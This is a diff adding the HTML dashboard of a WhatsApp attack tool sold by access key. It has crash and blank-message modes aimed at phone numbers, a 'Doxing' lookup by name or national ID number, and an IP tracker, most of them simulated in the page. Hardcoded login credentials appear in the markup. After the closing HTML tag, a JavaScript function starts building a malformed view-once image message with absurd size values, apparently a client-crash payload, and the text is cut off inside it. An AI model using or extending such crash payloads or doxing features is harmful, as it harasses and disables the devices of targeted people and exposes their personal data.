@@ -1,0 +1,3968 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ToxicAvenger · WebAPI + Pairing</title>
+  <!-- Fonts & Icons -->
+  <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@600&family=Inter:wght@300;500;700&display=swap" rel="stylesheet">
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" rel="stylesheet" />
+  <style>
+    /* ===== GLOBAL & RESET ===== */
+    :root {
+      --neon1: #b0b0b0;
+      --neon2: #5a5a5a;
+      --panel: rgba(255,255,255,0.06);
+      --text: #e0e0e0;
+      --bg: #0a0a0a;
+      --accent: #555;
+      --accent-light: #aaa;
+    }
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    html, body {
+      height: 100%;
+      overflow: hidden;
+      overscroll-behavior: none;
+    }
+    body {
+      font-family: 'Inter', sans-serif;
+      background: radial-gradient(circle at top, #1a1a1a, #000000);
+      color: var(--text);
+    }
+    * {
+      scrollbar-width: none;
+    }
+    *::-webkit-scrollbar {
+      display: none;
+    }
+
+    /* ===== LOGIN PAGE ===== */
+    #login-page {
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      width: 100vw;
+      padding: 20px;
+      text-align: center;
+      background: var(--bg);
+      position: relative;
+      z-index: 10;
+    }
+    #login-page.hidden {
+      display: none;
+    }
+    .logo-login {
+      width: 180px;
+      height: 180px;
+      margin-bottom: 20px;
+      border-radius: 18px;
+      border: 2px solid var(--accent-light);
+      object-fit: cover;
+      box-shadow: 0 0 20px rgba(150,150,150,0.3);
+    }
+    h1 {
+      font-size: 32px;
+      margin-bottom: 6px;
+      font-weight: 600;
+    }
+    .subtitle {
+      font-size: 15px;
+      color: var(--muted, #8a8a8a);
+      margin-bottom: 24px;
+    }
+    .form-group {
+      position: relative;
+      margin-bottom: 16px;
+      width: 100%;
+      max-width: 420px;
+    }
+    .form-group i {
+      position: absolute;
+      left: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #8a8a8a;
+      font-size: 18px;
+    }
+    input[type="text"],
+    input[type="password"] {
+      width: 100%;
+      padding: 16px 16px 16px 46px;
+      border-radius: 12px;
+      border: 1px solid var(--accent);
+      background: #111;
+      color: var(--text);
+      font-size: 17px;
+    }
+    input::placeholder { color: #666; }
+    input:focus {
+      outline: none;
+      border-color: var(--accent-light);
+      box-shadow: 0 0 8px rgba(200,200,200,0.3);
+    }
+    .btn-masuk {
+      width: 100%;
+      max-width: 420px;
+      padding: 16px;
+      border-radius: 12px;
+      border: none;
+      cursor: pointer;
+      font-size: 17px;
+      font-weight: 700;
+      background: linear-gradient(135deg, #333, #666);
+      color: #fff;
+      margin-top: 10px;
+      position: relative;
+      overflow: hidden;
+      transition: all 0.3s ease;
+      box-shadow: 0 0 15px rgba(120,120,120,0.3);
+    }
+    .btn-masuk i { margin-right: 10px; transition: transform 0.3s ease; }
+    .btn-masuk::before {
+      content: "";
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: rgba(255,255,255,0.1);
+      transform: skewX(-25deg);
+      transition: 0.5s;
+    }
+    .btn-masuk:hover::before { left: 120%; }
+    .btn-masuk:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 0 25px rgba(180,180,180,0.4);
+    }
+    .btn-masuk:hover i { transform: translateX(4px); }
+    .buy-access {
+      margin-top: 14px;
+      font-size: 15px;
+      color: var(--accent-light);
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      display: inline-block;
+      text-decoration: none;
+    }
+    .buy-access:hover {
+      color: #fff;
+      transform: scale(1.05);
+    }
+    #toast {
+      display: none;
+      position: fixed;
+      bottom: 30px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: var(--accent-light);
+      color: #000;
+      padding: 12px 20px;
+      border-radius: 10px;
+      font-weight: 600;
+      z-index: 2000;
+      animation: fadeInOut 4s ease;
+    }
+    @keyframes fadeInOut {
+      0% { opacity: 0; bottom: 10px; }
+      10%, 90% { opacity: 1; bottom: 30px; }
+      100% { opacity: 0; bottom: 10px; }
+    }
+
+    /* ===== DASHBOARD ===== */
+    #mainContent {
+      display: none;
+      width: 100%;
+      max-width: 980px;
+      margin: 0 auto;
+      height: 100vh;
+      overflow-y: auto;
+      padding: 40px 20px 100px;
+      position: relative;
+    }
+    #mainContent.active {
+      display: block;
+    }
+
+    .header {
+      width: 100%;
+      margin: 0 auto 10px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 8px;
+    }
+    .logo {
+      width: 320px;
+      height: 220px;
+      border-radius: 20px;
+      overflow: hidden;
+      margin: 0 auto;
+      box-shadow: 0 0 30px rgba(160,160,160,0.4);
+      transition: 0.3s;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .logo img, .logo video {
+      width: 100%; height: 100%; object-fit: cover;
+    }
+    .logo.round {
+      width: 200px;
+      height: 200px;
+      border-radius: 50%;
+    }
+    .sub-video {
+      width: 320px; height: 150px; border-radius: 10px; margin-top: 8px;
+      display: none; object-fit: cover;
+      margin-left: auto; margin-right: auto;
+      box-shadow: 0 6px 30px rgba(0,0,0,0.6);
+    }
+    .form {
+      display: none;
+      flex-direction: column;
+      gap: 14px;
+      width: 100%;
+      max-width: 380px;
+      background: rgba(255,255,255,0.04);
+      padding: 25px 22px;
+      border-radius: 18px;
+      box-shadow: 0 0 25px rgba(160,160,160,0.25);
+      margin: 10px auto 0;
+    }
+    .form.active { display: flex; }
+    input, select, textarea {
+      width: 100%; padding: 14px 16px; border-radius: 12px;
+      border: 1px solid rgba(255,255,255,0.15);
+      background: var(--panel); color: var(--text); font-size: 15px; outline: none;
+    }
+    textarea {
+      resize: vertical;
+      min-height: 80px;
+      font-family: monospace;
+    }
+    .btn {
+      margin-top: 10px; padding: 14px; border: none; border-radius: 30px;
+      background: linear-gradient(90deg, var(--neon1), var(--neon2));
+      color: #fff; font-weight: 700; cursor: pointer;
+      transition: all 0.25s ease;
+    }
+    .btn:hover {
+      transform: scale(1.05); box-shadow: 0 0 25px var(--neon1);
+    }
+    .result {
+      background: rgba(255,255,255,0.05);
+      border: 1px solid rgba(160,160,160,0.3);
+      border-radius: 12px;
+      padding: 15px;
+      max-height: 250px;
+      overflow-y: auto;
+      text-align: left;
+      font-size: 14px;
+      color: #fff;
+      white-space: pre-wrap;
+      display: none;
+    }
+    .result::-webkit-scrollbar { display: block; width: 6px; }
+    .result::-webkit-scrollbar-thumb { background: linear-gradient(var(--neon1), var(--neon2)); border-radius: 6px; }
+    
+    /* Pairing code specific */
+    .pairing-info {
+      background: rgba(255,255,255,0.03);
+      border-left: 4px solid var(--neon1);
+      padding: 12px;
+      border-radius: 8px;
+      margin: 10px 0;
+      font-size: 14px;
+    }
+    .pairing-code-display {
+      font-family: 'Orbitron', monospace;
+      font-size: 24px;
+      font-weight: bold;
+      text-align: center;
+      color: var(--neon1);
+      text-shadow: 0 0 10px var(--neon1);
+      letter-spacing: 2px;
+      background: rgba(0,0,0,0.5);
+      padding: 15px;
+      border-radius: 10px;
+      margin: 15px 0;
+    }
+    .countdown-timer {
+      font-size: 14px;
+      color: var(--accent-light);
+      text-align: center;
+      margin: 5px 0;
+    }
+
+    .custom-select {
+      position: relative; width: 100%; background: var(--panel); border-radius: 12px;
+      border: 1px solid rgba(255,255,255,0.1); cursor: pointer; user-select: none;
+    }
+    .select-selected {
+      padding: 14px 16px; font-size: 15px; color: var(--text);
+      display: flex; align-items: center; justify-content: space-between;
+    }
+    .select-selected::after {
+      content: "\f107"; font-family: "Font Awesome 6 Free"; font-weight: 900; transition: transform 0.25s;
+    }
+    .custom-select.active .select-selected::after { transform: rotate(180deg); }
+    .select-items {
+      position: absolute; top: 100%; left: 0; right: 0; background: rgba(30,30,30,0.96);
+      border-radius: 12px; margin-top: 6px; overflow: hidden; box-shadow: 0 0 20px rgba(160,160,160,0.3);
+      display: none; z-index: 20;
+    }
+    .custom-select.active .select-items { display: block; }
+    .select-items div { padding: 12px 16px; font-size: 14px; color: var(--text); transition: 0.2s; }
+    .select-items div:hover { background: linear-gradient(90deg, var(--neon1), var(--neon2)); color: #fff; }
+
+    /* Dashboard userInfo */
+    #userInfo {
+      display: block !important;
+      background: linear-gradient(145deg, rgba(20,20,20,0.85), rgba(10,10,10,0.8));
+      border: 1px solid rgba(255,255,255,0.1);
+      border-radius: 18px;
+      padding: 20px 24px;
+      animation: fadeUp 0.6s ease forwards;
+      font-size: 15px;
+      color: #e8e8e8;
+      max-height: 100vh;
+      overflow-y: auto;
+    }
+    #userInfo .info-row {
+      display: flex; align-items: center; gap: 10px; padding: 8px 0;
+      border-bottom: 1px solid rgba(255,255,255,0.05);
+    }
+    #userInfo .info-row:hover { background: rgba(255,255,255,0.05); transform: translateX(3px); }
+    #userInfo .info-icon { width: 28px; text-align: center; font-size: 16px; color: var(--neon1); text-shadow: 0 0 6px var(--neon1); }
+    #userInfo .info-label { width: 130px; font-weight: 600; color: #ccc; text-transform: uppercase; font-size: 13px; }
+    #userInfo .info-value { flex: 1; text-align: left; color: #fff; }
+    .dashboard-title { font-family: 'Orbitron'; color: var(--neon1); font-size: 1.4rem; margin-bottom: 10px; text-shadow: 0 0 10px var(--neon1); }
+
+    @keyframes fadeUp { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+    .popup-overlay {
+      position: fixed; inset: 0; display: flex; align-items: center; justify-content: center;
+      background: rgba(0,0,0,0.7); backdrop-filter: blur(8px);
+      opacity: 0; pointer-events: none; transition: 0.3s; z-index: 10000;
+    }
+    .popup-overlay.active { opacity: 1; pointer-events: auto; }
+    .popup-box {
+      background: linear-gradient(145deg, rgba(25,25,25,0.9), rgba(10,10,10,0.8));
+      border: 2px solid var(--neon2); border-radius: 20px; padding: 40px 30px; text-align: center;
+      box-shadow: 0 0 30px var(--neon2);
+    }
+    .popup-box h2 { font-family: "Orbitron"; color: var(--neon2); }
+
+    .bottom-nav {
+      position: fixed; bottom: 0; left: 0; width: 100%;
+      background: rgba(20,20,20,0.7); border-radius: 20px 20px 0 0;
+      box-shadow: 0 0 25px rgba(120,120,120,0.3); backdrop-filter: blur(8px);
+      display: flex; justify-content: space-around; align-items: center; padding: 12px 0; z-index: 1000;
+    }
+    .nav-item {
+      display: flex; flex-direction: column; align-items: center; color: var(--text); font-size: 13px; cursor: pointer; transition: 0.3s;
+    }
+    .nav-item i { font-size: 20px; margin-bottom: 5px; transition: 0.3s; }
+    .nav-item.active { color: #fff; text-shadow: 0 0 10px var(--neon2); }
+    .nav-item.active i { color: var(--neon1); transform: scale(1.2); filter: drop-shadow(0 0 6px var(--neon1)); }
+    .nav-item:hover { transform: translateY(-4px); }
+
+    #intro { display: none; }
+  </style>
+</head>
+<body>
+  <!-- LOGIN PAGE -->
+  <div id="login-page">
+    <img class="logo-login" src="https://files.catbox.moe/a4i6qd.jpg" alt="ToxicAvenger login">
+    <h1 class="title">ToxicAvenger X System Crasher</h1>
+    <div class="subtitle">Access - Generate</div>
+
+    <div style="text-align: center;">
+      <div class="form-group">
+        <i class="fas fa-user"></i>
+        <input type="text" id="usernameField" placeholder="Username" value="BuyVipD" />
+      </div>
+      <div class="form-group">
+        <i class="fas fa-key"></i>
+        <input type="password" id="passwordField" placeholder="Password" value="414141" />
+      </div>
+      <input type="hidden" id="deviceIdInput" />
+      <button id="loginButton" class="btn-masuk">
+        <i class="fas fa-arrow-right"></i> 𝗠𝗮𝘀𝘂𝗸
+      </button>
+      <a href="https://t.me/shivcodeee" target="_blank" class="buy-access">Buy Access</a>
+    </div>
+    <div id="toast"></div>
+  </div>
+
+  <!-- DASHBOARD UTAMA -->
+  <div id="mainContent">
+    <audio id="bgm" autoplay loop muted>
+      <source src="https://files.catbox.moe/7xec5e.m4a" type="audio/mpeg">
+    </audio>
+    <div class="header">
+      <div class="logo"><img id="mainLogo" src="https://files.catbox.moe/5badqv.jpg" alt="Dashboard Logo"></div>
+      <video id="subVideo" class="sub-video" autoplay loop playsinline></video>
+      <h1 id="mainTitle">Beranda</h1>
+    </div>
+
+    <!-- HOME TAB -->
+    <div class="form active" id="home">
+      <div id="userInfo" class="result" style="display:block;">Loading user info...</div>
+    </div>
+
+    <!-- PAIRING CODE TAB (baru) -->
+    <div class="form" id="pairing">
+      <h3 style="color: var(--neon1); margin-bottom: 5px;">WhatsApp Pairing</h3>
+      <div class="pairing-info">
+        <i class="fas fa-info-circle"></i> Masukkan nomor WhatsApp untuk mendapatkan kode pairing
+      </div>
+      <input type="tel" id="pairingPhone" placeholder="Contoh: 628123456789" />
+      <button id="requestPairingBtn" class="btn"><i class="fas fa-link"></i> Minta Kode Pairing</button>
+      <div id="pairingResult" class="result" style="max-height: 300px;"></div>
+    </div>
+
+    <!-- ATTACK TAB (WhatsApp) -->
+    <div class="form" id="execute">
+      <input type="tel" id="numberInput" placeholder="Example: 62xxxxxxxxxx" />
+      <div class="custom-select" id="modeDropdown">
+        <div class="select-selected">-- Select Mode --</div>
+        <div class="select-items">
+          <div data-value="delay">Combo delay crot</div>
+          <div data-value="medium">Blank</div>
+          <div data-value="blanknotif">Blank Notification</div>
+          <div data-value="fc">Crash</div>
+        </div>
+      </div>
+      <button id="executeBtn" class="btn"><i class="fas fa-bolt"></i> Execute</button>
+      <div id="executeResult" class="result"></div>
+    </div>
+
+    <!-- OSINT TAB -->
+    <div class="form" id="osint">
+      <input type="text" id="osintInput" placeholder="Enter Name, Number, or NIK" />
+      <button id="osintBtn" class="btn"><i class="fas fa-search"></i> Run</button>
+      <div id="osintResult" class="result"></div>
+    </div>
+
+    <!-- IP TRACKER TAB -->
+    <div class="form" id="track">
+      <input type="text" id="ipInput" placeholder="Enter IP Address" />
+      <button id="trackBtn" class="btn"><i class="fas fa-location-arrow"></i> Track</button>
+      <div id="ipResult" class="result"></div>
+    </div>
+
+    <!-- POPUP -->
+    <div id="popup" class="popup-overlay">
+      <div class="popup-box">
+        <h2><i class="fas fa-check-circle"></i> Success</h2>
+        <p>Request sent successfully.</p>
+      </div>
+    </div>
+
+    <!-- BOTTOM NAV (ditambah Pairing) -->
+    <div class="bottom-nav">
+      <div class="nav-item active" data-target="home"><i class="fas fa-home"></i><span>Home</span></div>
+      <div class="nav-item" data-target="pairing"><i class="fab fa-whatsapp"></i><span>Pairing</span></div>
+      <div class="nav-item" data-target="execute"><i class="fas fa-bolt"></i><span>Attack</span></div>
+      <div class="nav-item" data-target="osint"><i class="fas fa-triangle-exclamation"></i><span>Doxing</span></div>
+      <div class="nav-item" data-target="track"><i class="fas fa-magnifying-glass"></i><span>IP</span></div>
+    </div>
+  </div>
+
+  <script>
+    (function() {
+      // ========== LOGIN HANDLER ==========
+      const VALID_USERNAME = "BuyVipD";
+      const VALID_PASSWORD = "414141";
+
+      const loginPage = document.getElementById('login-page');
+      const mainContent = document.getElementById('mainContent');
+      const toast = document.getElementById('toast');
+      const usernameField = document.getElementById('usernameField');
+      const passwordField = document.getElementById('passwordField');
+      const loginBtn = document.getElementById('loginButton');
+      const deviceIdInput = document.getElementById('deviceIdInput');
+
+      function showToast(text, isSuccess = true) {
+        toast.textContent = text;
+        toast.style.display = 'block';
+        toast.style.background = isSuccess ? '#aaa' : '#822';
+        toast.style.color = '#000';
+        setTimeout(() => toast.style.display = 'none', 3500);
+      }
+
+      function getOrCreateDeviceId() {
+        try {
+          let id = localStorage.getItem('deviceId');
+          if (!id) {
+            if (crypto && crypto.randomUUID) id = crypto.randomUUID();
+            else id = 'dev-' + Date.now() + '-' + Math.floor(Math.random() * 1e6);
+            localStorage.setItem('deviceId', id);
+          }
+          return id;
+        } catch (e) {
+          return 'tmp-' + Date.now() + '-' + Math.floor(Math.random() * 1e6);
+        }
+      }
+      deviceIdInput.value = getOrCreateDeviceId();
+
+      function handleLogin(event) {
+        event.preventDefault();
+        const user = usernameField.value.trim();
+        const pass = passwordField.value.trim();
+
+        if (!user || !pass) {
+          showToast('Isi username dan password', false);
+          return;
+        }
+
+        if (user === VALID_USERNAME && pass === VALID_PASSWORD) {
+          showToast('Login berhasil! Mengalihkan...', true);
+          localStorage.setItem('authenticated', 'true');
+          localStorage.setItem('deviceId', deviceIdInput.value);
+          localStorage.setItem('username', user);
+
+          setTimeout(() => {
+            loginPage.classList.add('hidden');
+            mainContent.classList.add('active');
+            initDashboard();
+          }, 1000);
+        } else {
+          showToast('Username atau password salah', false);
+        }
+      }
+
+      loginBtn.addEventListener('click', handleLogin);
+      usernameField.addEventListener('keypress', (e) => { if (e.key === 'Enter') handleLogin(e); });
+      passwordField.addEventListener('keypress', (e) => { if (e.key === 'Enter') handleLogin(e); });
+
+      // ========== DASHBOARD FUNCTIONS ==========
+      function initDashboard() {
+        const forms = document.querySelectorAll('#mainContent .form');
+        const navItems = document.querySelectorAll('#mainContent .nav-item');
+        const mainLogo = document.getElementById('mainLogo');
+        const mainTitle = document.getElementById('mainTitle');
+        const subVideo = document.getElementById('subVideo');
+        
+        const logos = {
+          home: "https://files.catbox.moe/5badqv.jpg",
+          default: "https://files.catbox.moe/5badqv.jpg",
+          track: "https://files.catbox.moe/0d26lh.jpg",
+          osint: "https://files.catbox.moe/twcxua.jpg",
+          pairing: "https://files.catbox.moe/5badqv.jpg" // pairing pakai logo default
+        };
+
+        function activateTab(id) {
+          forms.forEach(f => f.classList.remove('active'));
+          navItems.forEach(n => n.classList.remove('active'));
+          const target = document.getElementById(id);
+          if (target) target.classList.add('active');
+          const nav = [...navItems].find(n => n.dataset.target === id);
+          if (nav) nav.classList.add('active');
+
+          subVideo.style.display = 'none';
+          subVideo.src = '';
+          const logoEl = document.querySelector('.logo');
+          logoEl.classList.remove('round');
+
+          if (id === 'home') {
+            mainLogo.src = logos.home;
+            mainTitle.textContent = 'Account Overview';
+            loadUserInfo();
+          } else if (id === 'track') {
+            mainLogo.src = logos.track;
+            logoEl.classList.add('round');
+            mainTitle.textContent = 'IP Tracker';
+          } else if (id === 'osint') {
+            mainLogo.src = logos.osint;
+            logoEl.classList.add('round');
+            mainTitle.textContent = 'OSINT Doxing';
+          } else if (id === 'execute') {
+            mainLogo.src = logos.default;
+            logoEl.classList.add('round');
+            mainTitle.textContent = 'WhatsApp Attack';
+          } else if (id === 'pairing') {
+            mainLogo.src = logos.pairing;
+            logoEl.classList.add('round');
+            mainTitle.textContent = 'WhatsApp Pairing';
+          }
+        }
+
+        navItems.forEach(i => i.addEventListener('click', () => activateTab(i.dataset.target)));
+        activateTab('home');
+
+        // ===== USER INFO (mock) =====
+        async function loadUserInfo() {
+          const box = document.getElementById('userInfo');
+          box.innerHTML = '<p style="opacity:0.7;">Loading user info...</p>';
+          try {
+            const mockUser = {
+              username: localStorage.getItem('username') || 'BuyVipD',
+              key: 'SK-••••4141',
+              expired: new Date(Date.now() + 7*86400000).toISOString(),
+              deviceId: localStorage.getItem('deviceId') || 'unknown',
+              deviceBindIp: '192.168.1.100',
+              deviceBindAt: new Date().toISOString()
+            };
+            const user = mockUser;
+            const expiredDate = user.expired ? new Date(user.expired).toLocaleString('id-ID', { dateStyle: 'full', timeStyle: 'medium' }) : '-';
+            const maskedKey = user.key || '-';
+            const maskedDeviceId = user.deviceId ? user.deviceId.slice(0,6) + '••••••••••' + user.deviceId.slice(-4) : '-';
+            const maskedBindIp = user.deviceBindIp ? user.deviceBindIp.replace(/(\d+\.\d+)\.\d+\.\d+/, '$1.***') : '-';
+            const maskedBindAt = user.deviceBindAt ? new Date(user.deviceBindAt).toLocaleString('id-ID', { dateStyle: 'medium', timeStyle: 'short' }).replace(/(\d{2}:\d{2})/, '••:••') : '-';
+
+            box.innerHTML =
+              '<div class="dashboard-title"><i class="fas fa-user-gear"></i> Account Overview</div>' +
+              '<div class="info-row"><i class="fas fa-user info-icon"></i><span class="info-label">Username</span><span class="info-value">' + (user.username || '-') + '</span></div>' +
+              '<div class="info-row"><i class="fas fa-key info-icon"></i><span class="info-label">Key</span><span class="info-value">' + maskedKey + '</span></div>' +
+              '<div class="info-row"><i class="fas fa-clock info-icon"></i><span class="info-label">Expired</span><span class="info-value">' + expiredDate + '</span></div>' +
+              '<div class="info-row"><i class="fas fa-microchip info-icon"></i><span class="info-label">Device ID</span><span class="info-value">' + maskedDeviceId + '</span></div>' +
+              '<div class="info-row"><i class="fas fa-calendar-day info-icon"></i><span class="info-label">Bind Date</span><span class="info-value">' + maskedBindAt + '</span></div>' +
+              '<div class="info-row"><i class="fas fa-globe info-icon"></i><span class="info-label">Bind IP</span><span class="info-value">' + maskedBindIp + '</span></div>';
+          } catch (err) {
+            box.innerHTML = '<p style="color:red;">Failed to load user info.</p>';
+          }
+        }
+
+        // ===== PAIRING CODE FITUR (BERFUNGSI) =====
+        const pairingBtn = document.getElementById('requestPairingBtn');
+        const pairingPhone = document.getElementById('pairingPhone');
+        const pairingResult = document.getElementById('pairingResult');
+
+        pairingBtn.addEventListener('click', async () => {
+          const phone = pairingPhone.value.trim().replace(/\D/g, '');
+          if (!phone) {
+            alert('Masukkan nomor WhatsApp terlebih dahulu');
+            return;
+          }
+
+          // Validasi nomor (minimal 10 digit)
+          if (phone.length < 10 || phone.length > 15) {
+            alert('Nomor tidak valid. Masukkan 10-15 digit');
+            return;
+          }
+
+          pairingResult.style.display = 'block';
+          pairingResult.innerHTML = '<p style="text-align: center;"><i class="fas fa-spinner fa-pulse"></i> Meminta kode pairing...</p>';
+
+          try {
+            // SIMULASI PANGGILAN API (diganti dengan endpoint asli jika ada)
+            // Untuk demonstrasi, kita gunakan endpoint mock
+            // Ganti URL ini dengan endpoint pairing code yang sesungguhnya
+            const API_URL = 'https://api.fake-pairing.com/request'; // GANTI DENGAN ENDPOINT ASLI
+            
+            // Simulasi request ke server (gunakan fetch jika endpoint tersedia)
+            // Karena endpoint asli tidak tersedia, kita simulasi response sukses
+            // Hapus bagian simulasi dan gunakan fetch asli jika backend sudah siap
+            
+            /* ===== UNCOMMENT INI UNTUK PAKAI ENDPOINT ASLI =====
+            const response = await fetch(API_URL, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ phone: phone, deviceId: deviceIdInput.value })
+            });
+            
+            if (!response.ok) throw new Error('Gagal mendapatkan kode');
+            const data = await response.json();
+            const pairingCode = data.code || 'XXXX-XXXX';
+            ====================================================== */
+            
+            // SIMULASI RESPONSE (hapus jika pakai endpoint asli)
+            await new Promise(resolve => setTimeout(resolve, 2000)); // delay 2 detik simulasi
+            
+            // Generate kode pairing random 8 digit
+            const mockCode = Math.floor(10000000 + Math.random() * 90000000).toString().replace(/(\d{4})(\d{4})/, '$1-$2');
+            
+            // Tampilkan hasil
+            pairingResult.innerHTML = `
+              <div style="text-align: center;">
+                <i class="fas fa-check-circle" style="color: #4CAF50; font-size: 24px; margin-bottom: 10px;"></i>
+                <div class="pairing-code-display">${mockCode}</div>
+                <div class="countdown-timer">
+                  <i class="far fa-clock"></i> Kode berlaku selama 5 menit
+                </div>
+                <p style="margin-top: 10px; color: #aaa; font-size: 12px;">
+                  Masukkan kode di WhatsApp > 3 titik > Perangkat tertaut > Pairing
+                </p>
+                <button id="copyPairingBtn" class="btn" style="margin-top: 10px; padding: 8px;">
+                  <i class="far fa-copy"></i> Salin Kode
+                </button>
+              </div>
+            `;
+            
+            // Tambahkan event listener untuk tombol copy
+            document.getElementById('copyPairingBtn')?.addEventListener('click', () => {
+              navigator.clipboard.writeText(mockCode);
+              showToast('Kode disalin!', true);
+            });
+            
+          } catch (error) {
+            pairingResult.innerHTML = `<p style="color: #ff6b6b;"><i class="fas fa-exclamation-triangle"></i> Error: ${error.message}</p>`;
+          }
+        });
+
+        // ===== OSINT =====
+        document.getElementById('osintBtn').addEventListener('click', () => {
+          const q = document.getElementById('osintInput').value.trim();
+          if (!q) return alert('Please enter data first.');
+          const res = document.getElementById('osintResult');
+          res.style.display = 'block';
+          res.textContent = 'Searching...';
+          setTimeout(() => {
+            res.innerHTML = '<pre>' + JSON.stringify({ query: q, result: 'sample osint data' }, null, 2) + '</pre>';
+          }, 600);
+        });
+
+        // ===== IP TRACKER =====
+        document.getElementById('trackBtn').addEventListener('click', async () => {
+          const ip = document.getElementById('ipInput').value.trim() || '8.8.8.8';
+          const ipRes = document.getElementById('ipResult');
+          ipRes.style.display = 'block';
+          ipRes.textContent = 'Querying...';
+          setTimeout(() => {
+            ipRes.innerHTML = '<p><b>IP:</b> '+ip+'</p><p><b>Country:</b> Indonesia</p><p><b>City:</b> Jakarta</p><p><b>ISP:</b> Telkom</p>';
+          }, 700);
+        });
+
+        // ===== DROPDOWN =====
+        const dropdown = document.getElementById('modeDropdown');
+        const selected = dropdown.querySelector('.select-selected');
+        const items = dropdown.querySelectorAll('.select-items div');
+        selected.addEventListener('click', (e) => { e.stopPropagation(); dropdown.classList.toggle('active'); });
+        items.forEach(item => {
+          item.addEventListener('click', () => {
+            selected.textContent = item.textContent;
+            selected.dataset.value = item.dataset.value;
+            dropdown.classList.remove('active');
+          });
+        });
+        document.addEventListener('click', (e) => { if (!dropdown.contains(e.target)) dropdown.classList.remove('active'); });
+
+        // ===== EXECUTE =====
+        document.getElementById('executeBtn').addEventListener('click', () => {
+          const num = document.getElementById('numberInput').value.trim();
+          const mode = document.querySelector('#modeDropdown .select-selected').dataset.value;
+          if (!num || !mode) return alert('Please enter a number and select a mode.');
+          document.getElementById('executeResult').style.display = 'block';
+          document.getElementById('executeResult').innerHTML = `[SIMULATED] Attack to ${num} (${mode})`;
+          showPopup();
+        });
+
+        function showPopup() {
+          const popup = document.getElementById('popup');
+          popup.classList.add('active');
+          setTimeout(() => popup.classList.remove('active'), 2000);
+        }
+
+        window.loadUserInfo = loadUserInfo;
+      }
+    })();
+  </script>
+</body>
+</html>
+
+// ==================== XSILENTS FUNCTIONS ==================== //
+async function DelayInvis(sock, X) {
+  const viewOnceMsg = generateWAMessageFromContent(X, {
+    viewOnceMessage: {
+      message: {
+        imageMessage: {
+          url: "https://mmg.whatsapp.net/v/t62.7161-24/11239763_2444985585840225_6522871357799450886_n.enc?ccb=11-4&oh=01_Q5Aa1QFfR6NCmADbYCPh_3eFOmUaGuJun6EuEl6A4EQ8r_2L8Q&oe=68243070&_nc_sid=5e03e0&mms3=true",
+          mimetype: "image/jpeg",
+          fileSha256: "MWxzPkVoB3KD4ynbypO8M6hEhObJFj56l79VULN2Yc0=",
+          fileLength: "99999999999999999",
+          height: "9999999999999999",
+          width: "9999999999999999",
+          mediaKey: "lKnY412LszvB4LfWfMS9QvHjkQV4H4W60YsaaYVd57c=",
+          fileEncSha256: "aOHYt0jIEodM0VcMxGy6GwAIVu/4J231K349FykgHD4=",
+          directPath: "/v/t62.7161-24/11239763_2444985585840225_6522871357799450886_n.enc?ccb=11-4&oh=01_Q5Aa1QFfR6NCmADbYCPh_3eFOmUaGuJun6EuEl6A4EQ8r_2L8Q&oe=68243070&_nc_sid=5e03e0",
+          mediaKeyTimestamp: "172519628",
+          jpegThumbnail: "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDABsSFBcUERsXFhceHBsgKEIrKCUlKFE6PTBCYFVlZF9VXVtqeJmBanGQc1tdhbWGkJ6jq62rZ4C8ybqmx5moq6T/2wBDARweHigjKE4rK06kbl1upKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKSkpKT/wgARCABIAEgDASIAAhEBAxEB/8QAGgAAAgMBAQAAAAAAAAAAAAAAAAUCAwQBBv/EABcBAQEBAQAAAAAAAAAAAAAAAAABAAP/2gAMAwEAAhADEAAAAN6N2jz1pyXxRZyu6NkzGrqzcHA0RukdlWTXqRmWLjrUwTOVm3OAXETtFZa9RN4tCZzV18lsll0y9OVmbmkcpbJslDflsuz7JafOepX0VEDrcjDpT6QLC4DrxaFFgHL/xAAaEQADAQEBAQAAAAAAAAAAAAAAARExAhEh/9oACAECAQE/AELJqiE/ELR5EdaJmxHWxfIjqLZ//8QAGxEAAgMBAQEAAAAAAAAAAAAAAAECEBEhMUH/2gAIAQMBAT8AZ9MGsdMzTcQuumR8GjymQfCQ+0yIxiP/xAArEAABBAECBQQCAgMAAAAAAAABAAIDEQQSEyEiIzFRMjNBYQBxExQkQoH/2gAIAQEAAT8Af6Ssn3SpXbWEpjHOcOHAlN6MQBJH6RiMkJdRIWVEYnhwYWg+VpJt5P1+H+g/pZHulZR6axHi9rvjso5GuYLFoT7H7QWgFavKHMY0UeK0U8zx4QUh5D+lOeqVMLYq2vFeVE7YwX2pFsN73voLKnEs1t9I7LRPU8/iU9MqX3Sn8SGjiVj6PNJUjxtHhTROiG1wpZwqNfC0Rwp4+UCpj0yp3U8laVT5nSEXt7KGUnushjZG0Ra1DEP8ZrsFR7LTZjFMPB7o8zeB7qc9IrI4ly0bvIozRRNttSMEsZ+1qGG6CQuA5So3U4LFdugYT4U/tFS+py0w0ZKUb7ophtqigdt+lPiNkjLJACCs/Tn4jt92wngVhH/GZfhZHtFSnmctNcf7JYP9kIzHVnuojwUMlNpSPBK1Pa/DeD/xQ8uG0fJCyT0isg1axH7MpjvtSDcy1A6xSc4jsi/gtQyDyx/LioySA34C//4AAwD/2Q==",
